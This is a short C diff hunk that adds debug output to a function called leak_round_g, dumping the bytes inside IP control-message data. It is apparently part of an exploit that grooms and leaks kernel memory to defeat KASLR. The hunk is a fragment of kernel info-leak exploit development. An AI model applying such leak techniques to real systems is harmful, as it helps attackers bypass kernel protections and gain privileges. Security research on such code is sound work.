@@ -1356,6 +1356,16 @@ static void leak_round_g(int mode)
                        mode, off, c->cmsg_level, c->cmsg_type, pad,
                        ps[0], pad>1?ps[1]:0, pad>2?ps[2]:0, pad>3?ps[3]:0);
             }
+            // original groom_kaslr reads data[1..3] inside CMSG_DATA for IP cmsgs
+            if (c->cmsg_level == IPPROTO_IP) {
+                unsigned char *d = (unsigned char *)CMSG_DATA(c);
+                size_t dlen = c->cmsg_len - ((char *)d - (char *)c);
+                if (dlen >= 1)
+                    printf("[i] 43654g d%d off=%ld lvl=%d type=%d dlen=%zu: %02x%02x%02x%02x%02x%02x%02x%02x\n",
+                           mode, (long)((char *)c - base), c->cmsg_level, c->cmsg_type, dlen,
+                           d[0], dlen>1?d[1]:0, dlen>2?d[2]:0, dlen>3?d[3]:0,
+                           dlen>4?d[4]:0, dlen>5?d[5]:0, dlen>6?d[6]:0, dlen>7?d[7]:0);
+            }
         }
     }
     close(udp);
